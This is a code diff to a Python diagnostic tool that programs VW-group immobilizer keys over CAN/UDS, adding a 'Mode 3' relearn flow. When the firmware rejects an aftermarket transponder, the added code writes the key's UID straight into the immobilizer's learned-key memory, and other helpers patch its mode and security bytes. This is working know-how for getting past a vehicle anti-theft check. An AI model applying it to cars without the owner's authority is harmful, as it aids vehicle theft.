+    # V850E2 17 Kombi (`FUN_ram_00175718`) enforces `P[0x42] <= 8` and has only 6 partner slots (`0..5`).
+    eff_partner_mask = (partner_mask & 0x3F) if getattr(link, "ecu_kind", "") == "kombi" else partner_mask
     req_02f7, _plain = build_fpke_02f7_payload(
         vin=vin,
         s0=s0,
@@ -5023,7 +5362,7 @@ def fpke_start_coil_key_learning(
         current_kc=kc,
         power_class=power_class,
         allowed_keys=allowed_keys,
-        partner_mask=partner_mask,
+        partner_mask=eff_partner_mask,
         key_flags=key_flags,
         status_5302=status_5302,
         force_local_coil=True,
@@ -5032,6 +5371,12 @@ def fpke_start_coil_key_learning(
         tr("can.fpke.sending_adaptation_block_2e_02f7_87_b", allowed_keys=allowed_keys)
     )
     link.request_uds(req_02f7, 0x6E, timeout=8.0)
+    if key_flags & 0x80:
+        link._saved_coil_key_flags = (None, key_flags & 0xFF)
+    else:
+        link._saved_coil_key_flags = None
+    link._active_coil_learn_mode = 2
+    link._active_coil_kc = kc
     poll = fpke_coil_poll_transponder(link, reporter=reporter)
     msg = tr(
         "can.fpke.learning_session_opened_2e_02f7_accepted_allowed",
@@ -5047,21 +5392,240 @@ def fpke_start_coil_key_learning(
     }
 
 
+def _register_own_locked_0x9911_key_in_eel67(
+    link: FpkeCanLink,
+    coil_id: str,
+    *,
+    kc_hex: str = "",
+    sl7_key: bytes | str | None = None,
+    expected_fd11_id: str | None = None,
+    reporter: OperationReporter = NULL_REPORTER,
+) -> bool:
+    """Register a cryptographically verified own-locked `0x9911` aftermarket key (`02EE` `0xBC`) in `EEL 0x0067` during `Mode 3`.
+
+    Genuine VAG factory keys (`0xBB11` / `0x8811`) pass `Mode 3` (`Job 6` + `Job 8`) natively over `2E 02E1`.
+    Previously cluster-learned aftermarket blank transponders (`word_0x060 == 0x9911`) authenticate `K_c` + `Slot A/B`
+    (`02EE` `transponder_own_unlisted == True`), so only `s26` (`word_0x060`) blocks `55BA.0`. Appending the verified
+    4-byte key UID into the next free `EEL 0x0067` slot keeps the aftermarket key working in the immobilizer.
+    """
+    clean_id = "".join(coil_id.split()).upper()
+    if len(clean_id) != 8 or clean_id in ("00000000", "FFFFFFFF"):
+        return False
+    if getattr(link, "ecu_kind", "") == "kombi":
+        from contitool.can.kombi import _kombi_register_own_locked_0x9911_key_in_eel67
+
+        return _kombi_register_own_locked_0x9911_key_in_eel67(
+            link,
+            clean_id,
+            sl7_key=sl7_key,
+            expected_fd11_id=expected_fd11_id,
+            reporter=reporter,
+        )
+
+    has_l8 = bool(getattr(link, "level8_active", False) or fpke_check_level8(link) is not None)
+    if not has_l8 and (not getattr(link, "via_gateway", False) or getattr(link, "gateway_burst", None) is not None):
+        with contextlib.suppress(Exception):
+            fpke_ensure_level8(link, wake_seconds=1.5, reporter=reporter)
+            has_l8 = bool(link.level8_active or fpke_check_level8(link) is not None)
+    if not has_l8:
+        return False
+
+    key_le = bytes.fromhex(clean_id)[::-1]
+    with contextlib.suppress(Exception):
+        link.request_uds(b"\x10\x60", 0x50, timeout=2.0)
+        try:
+            eff_kc_hex = kc_hex
+            if not eff_kc_hex:
+                saved_kc = getattr(link, "_active_coil_kc", None)
+                if isinstance(saved_kc, (bytes, bytearray)) and len(saved_kc) == 16:
+                    eff_kc_hex = bytes(saved_kc).hex()
+            r67_base, _, _ = _detect_fpke_nvm_ram_bases(link, eff_kc_hex)
+            r67_raw = bytearray(fpke_read_memory_0x23(link, r67_base, 37))
+            if len(r67_raw) != 37 or r67_raw == bytearray(b"\xaa" * 37):
+                return False
+            cur_allowed = r67_raw[0x20]
+            cur_learned = r67_raw[0x21] & 0x0F
+            if not (1 <= cur_allowed <= 8) or cur_learned >= cur_allowed:
+                return False
+            for slot in range(cur_learned):
+                if bytes(r67_raw[slot * 4 : (slot + 1) * 4]) == key_le:
+                    return True
+            r67_raw[cur_learned * 4 : (cur_learned + 1) * 4] = key_le
+            new_learned = cur_learned + 1
+            r67_raw[0x21] = (r67_raw[0x21] & 0xF0) | (new_learned & 0x0F)
+            fpke_write_memory_0x3d(link, r67_base, bytes(r67_raw))
+            reporter.info(tr("can.fpke.own_locked_0x9911_key_registered_eel67", coil_id=clean_id))
+            return True
+        finally:
+            with contextlib.suppress(Exception):
+                link.request_uds(b"\x10\x03", 0x50, timeout=2.0)
+    return False
+
+
+def fpke_start_relearn_existing_keys_mode3(
+    link: FpkeCanLink,
+    *,
+    kc_hex: str,
+    allowed_keys: int,
+    sl7_key: bytes | str | None = None,
+    expected_fd11_id: str | None = None,
+    reporter: OperationReporter = NULL_REPORTER,
+) -> dict[str, Any]:
+    """Enter ODIS WFS5 `Mode 3` (`Job 6` + `Job 8`) via `2E 02E1 <MAC> 01 <N>` to re-learn existing locked vehicle keys.
+
+    Unlike `2E 02F7` (`Mode 2 -> Mode 4/5`, `Job 7` + `Job 9`), which unconditionally attempts to overwrite `Slot A/B`
+    (`lf_op 0x19/0x1A`) and therefore fails with `7F 2E 25` on already-bound keys whose `Slot A/B` pages `0x070..0x07F`
+    are hardware-write-locked (`0xBB11`), `Mode 3` (`Job 6` + `Job 8`):
+      - Authenticates with `K_c` + `DID 0x02E0` 4-byte challenge `R` (no `S0 / S1` needed beforehand).
+      - Reads `Slot A` & `Slot B` read-only (`states 0x14..0x19`, `lf_op 0x05/0x06`) without touching `0x070..0x07F`.
+      - Commands each keyfob MCU over 125 kHz LF (`Job 8`, `0x081` + `0x22`) to snapshot its live 24-bit UHF Rolling
+        Counter and 32-bit UHF Serial ID into `EEL 0x006A` for `09 BCM` FFB adaptation.
+    """
+    from contitool.core.fpke import build_fpke_02e1_request
+
+    if not (1 <= int(allowed_keys) <= 8):
+        raise ValueError(f"allowed_keys must be in 1..8, got {allowed_keys}")
+    kc_clean = "".join(kc_hex.split())
+    if len(kc_clean) != 32:
+        raise ValueError(tr("core.fpke.current_kc_must_be_16_bytes"))
+    kc = bytes.fromhex(kc_clean)
+    if kc in (b"\xff" * 16, b"\x00" * 16, b"\xaa" * 16):
+        raise ValueError(tr("core.fpke.refusing_build_02f7_blank_erased_sentinel_current"))
+
+    if not getattr(link, "via_gateway", False):
+        link.start_keepalive()
+    link.request_uds(b"\x10\x03", 0x50, timeout=2.0)
+    st_02ef = link.request_uds(b"\x22\x02\xef", 0x62, timeout=2.0)[3:]
+    if len(st_02ef) > 1 and st_02ef[1] > 0:
+        raise RuntimeError(tr("can.fpke.class_1_02e1_01_lockout_timer_active", minutes=st_02ef[1]))
+
+    r_02e0 = link.request_uds(b"\x22\x02\xe0", 0x62, timeout=2.0)
+    if len(r_02e0) < 7:
+        raise RuntimeError(f"Invalid DID 0x02E0 challenge response: {r_02e0.hex()}")
+    challenge_r = bytes(r_02e0[3:7])
+
+    prev_saved_flags = getattr(link, "_saved_coil_key_flags", None)
+    prev_learn_mode = getattr(link, "_active_coil_learn_mode", None)
+    prev_coil_kc = getattr(link, "_active_coil_kc", None)
+    link._saved_coil_key_flags = None
+    link._active_coil_learn_mode = 3
+    link._active_coil_kc = kc
+
+    req = build_fpke_02e1_request(0x01, int(allowed_keys), kc=kc, challenge_r=challenge_r)
+    reporter.info(tr("can.fpke.opening_odis_mode3_relearn_2e_02e1_01", allowed_keys=allowed_keys))
+
+    own_0x9911_recovered = False
+    mode3_committed = False
+    try:
+        link.request_uds(req, 0x6E, timeout=12.0)
+        mode3_committed = True
+    except UdsNegativeResponse as exc:
+        if exc.sid == 0x2E and exc.nrc == 0x25:
+            # Firmware `0x0013A6E4` already entered `Mode 3` (`allowed_keys = N, learned = 0`) before polling Key #1.
+            diag_poll = fpke_coil_poll_transponder(link, reporter=reporter)
+            if diag_poll.get("mode_family") == 3:
+                mode3_committed = True
+            coil_id = diag_poll.get("coil_key_id")
+            tp_locked = bool(diag_poll.get("transponder_locked"))
+            tp_known = bool(diag_poll.get("transponder_known"))
+            tp_var_ok = bool(diag_poll.get("transponder_var_ok"))
+            if not coil_id and diag_poll.get("mode_family") == 3:
+                msg_wait = tr(
+                    "can.fpke.odis_mode3_opened_waiting_first_key",
+                    allowed_keys=allowed_keys,
+                )
+                reporter.success(msg_wait)
+                return {
+                    "ok": True,
+                    "mode": 3,
+                    "summary": msg_wait,
+                    "allowed_keys": int(allowed_keys),
+                    "learned_keys": diag_poll["learned_keys"],
+                    "remaining_keys": diag_poll["remaining_keys"],
+                    "learned_key_ids": diag_poll["learned_key_ids"],
+                    "own_locked_0x9911_recovered": False,
+                    "poll": diag_poll,
+                }
+            if coil_id and tp_locked and tp_var_ok and not tp_known:
+                if _register_own_locked_0x9911_key_in_eel67(
+                    link,
+                    coil_id,
+                    kc_hex=kc_clean,
+                    sl7_key=sl7_key,
+                    expected_fd11_id=expected_fd11_id,
+                    reporter=reporter,
+                ):
+                    own_0x9911_recovered = True
+                    mode3_committed = True
+                else:
+                    raise RuntimeError(
+                        tr("can.fpke.mode3_own_locked_0x9911_needs_direct_access", coil_id=coil_id)
+                    ) from exc
+            elif coil_id and tp_locked and not tp_known:
+                raise RuntimeError(
+                    tr("can.fpke.key_learning_lf_coil_rejected_nrc_0x25_2", coil_id=coil_id)
+                ) from exc
+            elif coil_id and not tp_locked:
+                raise RuntimeError(
+                    tr("can.fpke.mode3_blank_key_rejected_use_1a", coil_id=coil_id)
+                ) from exc
+            else:
+                raise RuntimeError(
+                    tr("can.fpke.key_learning_lf_coil_rejected_nrc_0x25_4")
+                ) from exc
+        else:
+            raise
+    finally:
+        if not mode3_committed:
+            link._saved_coil_key_flags = prev_saved_flags
+            link._active_coil_learn_mode = prev_learn_mode
+            link._active_coil_kc = prev_coil_kc
+
+    poll = fpke_coil_poll_transponder(link, reporter=reporter)
+    learned = poll["learned_keys"]
+    rem = poll["remaining_keys"]
+    ids_str = ", ".join(poll["learned_key_ids"]) if poll["learned_key_ids"] else (poll["coil_key_id"] or "—")
+    msg = tr(
+        "can.fpke.odis_mode3_opened_first_key_relearned",
+        learned=learned,
+        allowed_keys=allowed_keys,
+        rem=rem,
+        ids_str=ids_str,
+    )
+    reporter.success(msg)
+    return {
+        "ok": True,
+        "mode": 3,
+        "summary": msg,
+        "allowed_keys": int(allowed_keys),
+        "learned_keys": learned,
+        "remaining_keys": rem,
+        "learned_key_ids": poll["learned_key_ids"],
+        "coil_key_id": poll["coil_key_id"],
+        "own_locked_0x9911_recovered": own_0x9911_recovered,
+        "poll": poll,
+    }
+
+
 def fpke_learn_next_key_on_coil(
     link: FpkeCanLink,
     *,
-    param: int = 0x00,
+    param: int = 0x01,
+    sl7_key: bytes | str | None = None,
+    expected_fd11_id: str | None = None,
     reporter: OperationReporter = NULL_REPORTER,
 ) -> dict[str, Any]:
-    """Step 2 of LF coil key learning: send `2E 02E1 00 00 40 <param>` to program/register the transponder currently in the LF coil."""
+    """Step 2 of LF coil key learning: send `2E 02E1 00 00 40 <param>` (default `40 01`, ODIS stepped LF coil trigger)."""
     from contitool.core.fpke import build_fpke_02e1_request
 
-    link.start_keepalive()
+    if not getattr(link, "via_gateway", False):
+        link.start_keepalive()
     link.request_uds(b"\x10\x03", 0x50, timeout=2.0)
     req = build_fpke_02e1_request(0x40, param & 0xFF)
     reporter.info(
         tr("can.fpke.starting_key_learning_stock_lf_coil_2e")
     )
+    own_0x9911_recovered = False
     try:
         link.request_uds(req, 0x6E, timeout=12.0)
     except UdsNegativeResponse as exc:
@@ -5074,25 +5638,40 @@ def fpke_learn_next_key_on_coil(
             tp_known = bool(diag_poll.get("transponder_known")) if diag_poll else False
             tp_var_ok = bool(diag_poll.get("transponder_var_ok")) if diag_poll else False
             if coil_id and tp_locked and tp_var_ok and not tp_known:
-                raise RuntimeError(
-                    tr("can.fpke.key_learning_lf_coil_rejected_nrc_0x25_own_locked", coil_id=coil_id)
-                ) from exc
-            if coil_id and tp_locked and not tp_known:
+                if getattr(link, "_active_coil_learn_mode", None) == 3 and _register_own_locked_0x9911_key_in_eel67(
+                    link,
+                    coil_id,
+                    sl7_key=sl7_key,
+                    expected_fd11_id=expected_fd11_id,
+                    reporter=reporter,
+                ):
+                    own_0x9911_recovered = True
+                else:
+                    raise RuntimeError(
+                        tr("can.fpke.key_learning_lf_coil_rejected_nrc_0x25_own_locked", coil_id=coil_id)
+                    ) from exc
+            elif coil_id and tp_locked and not tp_known:
                 raise RuntimeError(
                     tr("can.fpke.key_learning_lf_coil_rejected_nrc_0x25_2", coil_id=coil_id)
                 ) from exc
-            if coil_id and tp_known:
+            elif coil_id and tp_known:
                 raise RuntimeError(
                     tr("can.fpke.key_learning_lf_coil_rejected_nrc_0x25_3", coil_id=coil_id)
                 ) from exc
-            if not coil_id:
+            elif not coil_id:
                 raise RuntimeError(
                     tr("can.fpke.key_learning_lf_coil_rejected_nrc_0x25_4")
                 ) from exc
-            raise RuntimeError(
-                tr("can.fpke.key_learning_lf_coil_rejected_nrc_0x25", coil_id=coil_id)
-            ) from exc
-        raise
+            else:
+                if getattr(link, "_active_coil_learn_mode", None) == 3:
+                    raise RuntimeError(
+                        tr("can.fpke.mode3_blank_key_rejected_use_1a", coil_id=coil_id)
+                    ) from exc
+                raise RuntimeError(
+                    tr("can.fpke.key_learning_lf_coil_rejected_nrc_0x25", coil_id=coil_id)
+                ) from exc
+        else:
+            raise
     poll = fpke_coil_poll_transponder(link, reporter=reporter)
     learned = poll["learned_keys"]
     rem = poll["remaining_keys"]
@@ -5106,8 +5685,67 @@ def fpke_learn_next_key_on_coil(
         "remaining_keys": rem,
         "learned_key_ids": poll["learned_key_ids"],
         "coil_key_id": poll["coil_key_id"],
+        "own_locked_0x9911_recovered": own_0x9911_recovered,
         "poll": poll,
     }
+
+
+def _try_exit_learning_via_02e1_02(
+    link: FpkeCanLink,
+    kc_bytes: bytes | None,
+    *,
+    sync_channel3: bool = False,
+    already_mode1_ok: bool = False,
+    reporter: OperationReporter = NULL_REPORTER,
+) -> tuple[bool, bool, bool]:
+    """Exit `Mode 3 / 4 / 5 -> Mode 1` cleanly via ODIS `2E 02E1 <MAC> 02 <learned>`, optionally followed by `80 02` Ch 3 sync.
+
+    Returns `(exited_via_02, synced_ch3_via_80_02, fallback_without_ch3)`.
+    """
+    from contitool.core.fpke import build_fpke_02e1_request, decode_fpke_02ed
+
+    if kc_bytes is None or len(kc_bytes) != 16 or kc_bytes in (b"\xff" * 16, b"\x00" * 16, b"\xaa" * 16):
+        return False, False, False
+
+    link.request_uds(b"\x10\x03", 0x50, timeout=2.0)
+    st_02ed = link.request_uds(b"\x22\x02\xed", 0x62, timeout=2.0)[3:]
+    d_02ed = decode_fpke_02ed(st_02ed)
+    cur_learned = int(d_02ed["learned_keys"])
+    if not (0 <= cur_learned <= 8):
+        return False, False, False
+
+    auto_exited_mode1 = (
+        already_mode1_ok and int(d_02ed["life_state"]) == 2 and int(d_02ed["remaining_keys"]) == 0
+    )
+    if not auto_exited_mode1:
+        r_02e0 = link.request_uds(b"\x22\x02\xe0", 0x62, timeout=2.0)
+        if len(r_02e0) < 7:
+            return False, False, False
+        challenge_r = bytes(r_02e0[3:7])
+
+        req_02 = build_fpke_02e1_request(0x02, cur_learned, kc=kc_bytes, challenge_r=challenge_r)
+        try:
+            link.request_uds(req_02, 0x6E, timeout=8.0)
+        except UdsNegativeResponse as exc:
+            if already_mode1_ok and exc.nrc == 0x22:
+                st_recheck = link.request_uds(b"\x22\x02\xed", 0x62, timeout=2.0)[3:]
+                d_recheck = decode_fpke_02ed(st_recheck)
+                if int(d_recheck["life_state"]) == 2 and int(d_recheck["remaining_keys"]) == 0:
+                    cur_learned = int(d_recheck["learned_keys"])
+                else:
+                    raise
+            else:
+                raise
+
+    if not sync_channel3 or cur_learned == 0:
+        return True, False, False
+
+    try:
+        link.request_uds(build_fpke_02e1_request(0x80, 0x02), 0x6E, timeout=20.0)
+        return True, True, False
+    except Exception:
+        reporter.info(tr("common.node_0x0e_bcm_09_did_not_answer"))
+        return True, False, True
 
 
 def fpke_finish_coil_key_learning(
@@ -5115,36 +5753,57 @@ def fpke_finish_coil_key_learning(
     *,
     sync_channel3: bool = False,
     restore_key_flags: int | None = None,
+    kc_hex: str = "",
     reporter: OperationReporter = NULL_REPORTER,
 ) -> dict[str, Any]:
-    """Step 3 of LF coil key learning: send `2E 02E1 00 00 80 00` (or `80 01`) to exit learning mode (`mode -> 1`) and erase `S0/S1`."""
+    """Step 3 of LF coil key learning: finalize `mode -> 1` via `2E 02E1 80 00/01` or ODIS `Mode 3` `2E 02E1 <MAC> 02 <N>` (+ `80 02`)."""
     from contitool.core.fpke import build_fpke_02e1_request
 
-    link.start_keepalive()
+    if not getattr(link, "via_gateway", False):
+        link.start_keepalive()
 
-    # Restore KESSY key_over_can flag (0x5303 bit 7) in RAM before 80 00 flushes EEL 0x68 to DataFlash
-    saved_pair = link._saved_coil_key_flags
-    eff_restore_flags = restore_key_flags if restore_key_flags is not None else (saved_pair[1] if saved_pair else None)
+    kc_bytes: bytes | None = None
+    kc_clean = "".join(kc_hex.split())
+    if len(kc_clean) == 32:
+        with contextlib.suppress(ValueError):
+            kc_bytes = bytes.fromhex(kc_clean)
+    if kc_bytes is None:
+        saved_kc = getattr(link, "_active_coil_kc", None)
+        if isinstance(saved_kc, (bytes, bytearray)) and len(saved_kc) == 16:
+            kc_bytes = bytes(saved_kc)
+
+    # Restore KESSY key_over_can flag (0x5303 bit 7) in RAM before 80 00 flushes EEL 0x68 to DataFlash (not needed in Mode 3)
+    saved_pair = getattr(link, "_saved_coil_key_flags", None)
+    is_mode3 = getattr(link, "_active_coil_learn_mode", None) == 3
+    eff_restore_flags = (
+        None
+        if is_mode3
+        else (restore_key_flags if restore_key_flags is not None else (saved_pair[1] if saved_pair else None))
+    )
     needs_kessy_restore = eff_restore_flags is not None and bool(eff_restore_flags & 0x80)
     kessy_restored = False
     if needs_kessy_restore and eff_restore_flags is not None:
         has_l8 = link.level8_active or fpke_check_level8(link) is not None
-        if not has_l8 and not link.via_gateway:
+        if not has_l8 and (not link.via_gateway or getattr(link, "gateway_burst", None) is not None):
             with contextlib.suppress(Exception):
                 fpke_ensure_level8(link, wake_seconds=1.5, reporter=reporter)
                 has_l8 = bool(link.level8_active or fpke_check_level8(link) is not None)
         if has_l8:
             with contextlib.suppress(Exception):
                 link.request_uds(b"\x10\x60", 0x50, timeout=2.0)
-                flag_addr = (
-                    saved_pair[0]
-                    if (saved_pair is not None and saved_pair[0] is not None)
-                    else (_detect_fpke_nvm_ram_bases(link)[1] + 0x4B)
-                )
-                cur_b = fpke_read_memory_0x23(link, flag_addr, 1)[0]
-                base_b = 0x00 if cur_b in (0xAA, 0xFF) else (cur_b & 0x3F)
-                fpke_write_memory_0x3d(link, flag_addr, bytes([base_b | (eff_restore_flags & 0xC0)]))
-                kessy_restored = True
+                try:
+                    flag_addr = (
+                        saved_pair[0]
+                        if (saved_pair is not None and saved_pair[0] is not None)
+                        else (_detect_fpke_nvm_ram_bases(link)[1] + 0x4B)
+                    )
+                    cur_b = fpke_read_memory_0x23(link, flag_addr, 1)[0]
+                    base_b = 0x00 if cur_b in (0xAA, 0xFF) else (cur_b & 0x3F)
+                    fpke_write_memory_0x3d(link, flag_addr, bytes([base_b | (eff_restore_flags & 0xC0)]))
+                    kessy_restored = True
+                finally:
+                    with contextlib.suppress(Exception):
+                        link.request_uds(b"\x10\x03", 0x50, timeout=2.0)
 
     link.request_uds(b"\x10\x03", 0x50, timeout=2.0)
     param = 0x01 if sync_channel3 else 0x00
@@ -5152,10 +5811,12 @@ def fpke_finish_coil_key_learning(
     used_fallback_80_00 = False
     promoted_mode2 = False
     direct_l8_finalized = False
+    exited_via_02 = False
+    synced_ch3_via_80_02 = False
 
     def _ensure_l8_for_finish() -> bool:
         has_l8 = bool(link.level8_active or fpke_check_level8(link) is not None)
-        if not has_l8 and not link.via_gateway:
+        if not has_l8 and (not link.via_gateway or getattr(link, "gateway_burst", None) is not None):
             with contextlib.suppress(Exception):
                 fpke_ensure_level8(link, wake_seconds=1.5, reporter=reporter)
                 has_l8 = bool(link.level8_active or fpke_check_level8(link) is not None)
@@ -5169,25 +5830,34 @@ def fpke_finish_coil_key_learning(
             return False
         with contextlib.suppress(Exception):
             link.request_uds(b"\x10\x60", 0x50, timeout=2.0)
-            r67_base, r68_base, _ = _detect_fpke_nvm_ram_bases(link)
-            changed = False
-            r67_raw = bytearray(fpke_read_memory_0x23(link, r67_base, 37))
-            if len(r67_raw) == 37 and r67_raw != bytearray(b"\xaa" * 37):
-                cur_allowed = r67_raw[0x20]
-                cur_learned = r67_raw[0x21] & 0x0F
-                if 0 < cur_learned < cur_allowed <= 8:
-                    r67_raw[0x20] = cur_learned
-                    fpke_write_memory_0x3d(link, r67_base, bytes(r67_raw))
+            try:
+                r67_base, r68_base, _ = _detect_fpke_nvm_ram_bases(link)
+                changed = False
+                r67_raw = bytearray(fpke_read_memory_0x23(link, r67_base, 37))
+                if len(r67_raw) == 37 and r67_raw != bytearray(b"\xaa" * 37):
+                    cur_allowed = r67_raw[0x20]
+                    cur_learned = r67_raw[0x21] & 0x0F
+                    r67_dirty = False
+                    if 0 < cur_learned < cur_allowed <= 8:
+                        r67_raw[0x20] = cur_learned
+                        r67_dirty = True
+                    if r67_raw[0x23] not in (0x00, 0xAA, 0xFF):
+                        r67_raw[0x23] = 0x00  # clear failed-UHF slot mask so 80 00 clears B128B00
+                        r67_dirty = True
+                    if r67_dirty:
+                        fpke_write_memory_0x3d(link, r67_base, bytes(r67_raw))
+                        changed = True
+                r68_tail = bytearray(fpke_read_memory_0x23(link, r68_base + 0x42, 10))
+                if len(r68_tail) == 10 and r68_tail[7] in (2, 3):
+                    r68_tail[7] = 0x05
+                    fpke_write_memory_0x3d(link, r68_base + 0x42, bytes(r68_tail))
                     changed = True
-            r68_tail = bytearray(fpke_read_memory_0x23(link, r68_base + 0x42, 10))
-            if len(r68_tail) == 10 and r68_tail[7] in (2, 3):
-                r68_tail[7] = 0x05
-                fpke_write_memory_0x3d(link, r68_base + 0x42, bytes(r68_tail))
-                changed = True
-            link.request_uds(b"\x10\x03", 0x50, timeout=2.0)
-            if changed:
-                promoted_mode2 = True
-                return True
+                if changed:
+                    promoted_mode2 = True
+                    return True
+            finally:
+                with contextlib.suppress(Exception):
+                    link.request_uds(b"\x10\x03", 0x50, timeout=2.0)
         return False
 
     def _direct_l8_exit_learning_mode() -> bool:
@@ -5197,66 +5867,100 @@ def fpke_finish_coil_key_learning(
             return False
         with contextlib.suppress(Exception):
             link.request_uds(b"\x10\x60", 0x50, timeout=2.0)
-            r67_base, r68_base, r69_base = _detect_fpke_nvm_ram_bases(link)
-            r67_raw = bytearray(fpke_read_memory_0x23(link, r67_base, 37))
-            if len(r67_raw) == 37 and r67_raw != bytearray(b"\xaa" * 37):
-                cur_learned = r67_raw[0x21] & 0x0F
-                if 0 < cur_learned <= 8 and r67_raw[0x20] != cur_learned:
-                    r67_raw[0x20] = cur_learned
-                    fpke_write_memory_0x3d(link, r67_base, bytes(r67_raw))
-            r68_tail = bytearray(fpke_read_memory_0x23(link, r68_base + 0x42, 10))
-            if len(r68_tail) == 10:
-                if r68_tail[0] in (0xAA, 0xFF):
-                    r68_tail[0] = 0x00
-                else:
-                    r68_tail[0] &= ~0x01  # clear S0/S1 present bit
-                r68_tail[1:7] = b"\x00" * 6
-                r68_tail[7] = 0x01  # immo_mode := 1 (normal mode)
-                if needs_kessy_restore and eff_restore_flags is not None:
-                    cur_b = r68_tail[9]
-                    base_b = 0x00 if cur_b in (0xAA, 0xFF) else (cur_b & 0x3F)
-                    r68_tail[9] = base_b | (eff_restore_flags & 0xC0)
-                    kessy_restored = True
-                fpke_write_memory_0x3d(link, r69_base, b"\xaa" * 32)
-                fpke_write_memory_0x3d(link, r68_base + 0x42, bytes(r68_tail))
-                link.request_uds(b"\x10\x03", 0x50, timeout=2.0)
-                direct_l8_finalized = True
-                return True
+            try:
+                r67_base, r68_base, r69_base = _detect_fpke_nvm_ram_bases(link)
+                r67_raw = bytearray(fpke_read_memory_0x23(link, r67_base, 37))
+                if len(r67_raw) == 37 and r67_raw != bytearray(b"\xaa" * 37):
+                    cur_learned = r67_raw[0x21] & 0x0F
+                    r67_dirty = False
+                    if 0 < cur_learned <= 8 and r67_raw[0x20] != cur_learned:
+                        r67_raw[0x20] = cur_learned
+                        r67_dirty = True
+                    if r67_raw[0x23] not in (0x00, 0xAA, 0xFF):
+                        r67_raw[0x23] = 0x00
+                        r67_dirty = True
+                    if r67_dirty:
+                        fpke_write_memory_0x3d(link, r67_base, bytes(r67_raw))
+                r68_tail = bytearray(fpke_read_memory_0x23(link, r68_base + 0x42, 10))
+                if len(r68_tail) == 10:
+                    if r68_tail[0] in (0xAA, 0xFF):
+                        r68_tail[0] = 0x00
+                    else:
+                        r68_tail[0] &= ~0x01  # clear S0/S1 present bit
+                    r68_tail[1:7] = b"\x00" * 6
+                    r68_tail[7] = 0x01  # immo_mode := 1 (normal mode)
+                    if needs_kessy_restore and eff_restore_flags is not None:
+                        cur_b = r68_tail[9]
+                        base_b = 0x00 if cur_b in (0xAA, 0xFF) else (cur_b & 0x3F)
+                        r68_tail[9] = base_b | (eff_restore_flags & 0xC0)
+                        kessy_restored = True
+                    fpke_write_memory_0x3d(link, r69_base, b"\xaa" * 32)
+                    fpke_write_memory_0x3d(link, r68_base + 0x42, bytes(r68_tail))
+                    direct_l8_finalized = True
+                    return True
+            finally:
+                with contextlib.suppress(Exception):
+                    link.request_uds(b"\x10\x03", 0x50, timeout=2.0)
         return False
 
-    try:
-        link.request_uds(req, 0x6E, timeout=20.0 if sync_channel3 else 8.0)
-    except Exception as exc:
-        if _promote_mode2_if_needed(exc):
-            try:
-                link.request_uds(req, 0x6E, timeout=20.0 if sync_channel3 else 8.0)
-            except Exception as retry_exc:
-                if not sync_channel3:
-                    if not _direct_l8_exit_learning_mode():
-                        raise retry_exc from exc
-                else:
-                    if not (isinstance(retry_exc, UdsNegativeResponse) and retry_exc.nrc in (0x7F, 0x22)):
-                        reporter.info(tr("common.node_0x0e_bcm_09_did_not_answer"))
+    if is_mode3 and kc_bytes is not None:
+        with contextlib.suppress(Exception):
+            exited_via_02, synced_ch3_via_80_02, fb_no_ch3 = _try_exit_learning_via_02e1_02(
+                link,
+                kc_bytes,
+                sync_channel3=sync_channel3,
+                already_mode1_ok=True,
+                reporter=reporter,
+            )
+            if fb_no_ch3:
+                used_fallback_80_00 = True
+
+    if not exited_via_02:
+        try:
+            link.request_uds(req, 0x6E, timeout=20.0 if sync_channel3 else 8.0)
+        except Exception as exc:
+            with contextlib.suppress(Exception):
+                exited_via_02, synced_ch3_via_80_02, fb_no_ch3 = _try_exit_learning_via_02e1_02(
+                    link,
+                    kc_bytes,
+                    sync_channel3=sync_channel3,
+                    reporter=reporter,
+                )
+                if fb_no_ch3:
+                    used_fallback_80_00 = True
+            if not exited_via_02:
+                if _promote_mode2_if_needed(exc):
                     try:
-                        link.request_uds(build_fpke_02e1_request(0x80, 0x00), 0x6E, timeout=8.0)
-                        used_fallback_80_00 = True
-                    except Exception:
+                        link.request_uds(req, 0x6E, timeout=20.0 if sync_channel3 else 8.0)
+                    except Exception as retry_exc:
+                        if not sync_channel3:
+                            if not _direct_l8_exit_learning_mode():
+                                raise retry_exc from exc
+                        else:
+                            if not (isinstance(retry_exc, UdsNegativeResponse) and retry_exc.nrc in (0x7F, 0x22)):
+                                reporter.info(tr("common.node_0x0e_bcm_09_did_not_answer"))
+                            try:
+                                link.request_uds(build_fpke_02e1_request(0x80, 0x00), 0x6E, timeout=8.0)
+                                used_fallback_80_00 = True
+                            except Exception:
+                                if not _direct_l8_exit_learning_mode():
+                                    raise
+                else:
+                    if not sync_channel3:
                         if not _direct_l8_exit_learning_mode():
                             raise
-        else:
-            if not sync_channel3:
-                if not _direct_l8_exit_learning_mode():
-                    raise
-            else:
-                if not (isinstance(exc, UdsNegativeResponse) and exc.nrc in (0x7F, 0x22)):
-                    reporter.info(tr("common.node_0x0e_bcm_09_did_not_answer"))
-                try:
-                    link.request_uds(build_fpke_02e1_request(0x80, 0x00), 0x6E, timeout=8.0)
-                    used_fallback_80_00 = True
-                except Exception:
-                    if not _direct_l8_exit_learning_mode():
-                        raise
+                    else:
+                        if not (isinstance(exc, UdsNegativeResponse) and exc.nrc in (0x7F, 0x22)):
+                            reporter.info(tr("common.node_0x0e_bcm_09_did_not_answer"))
+                        try:
+                            link.request_uds(build_fpke_02e1_request(0x80, 0x00), 0x6E, timeout=8.0)
+                            used_fallback_80_00 = True
+                        except Exception:
+                            if not _direct_l8_exit_learning_mode():
+                                raise
 
+    link._active_coil_learn_mode = None
+    link._active_coil_kc = None
     if not needs_kessy_restore or kessy_restored:
         link._saved_coil_key_flags = None
 
@@ -5276,6 +5980,8 @@ def fpke_finish_coil_key_learning(
         "remaining_keys": poll["remaining_keys"],
         "learned_key_ids": poll["learned_key_ids"],
         "key_list_crc32": key_crc_hex,
+        "exited_via_mode3_02": exited_via_02,
+        "synced_channel3_via_80_02": synced_ch3_via_80_02,
         "used_fallback_80_00": used_fallback_80_00,
         "promoted_mode2": promoted_mode2,
         "direct_l8_finalized": direct_l8_finalized,
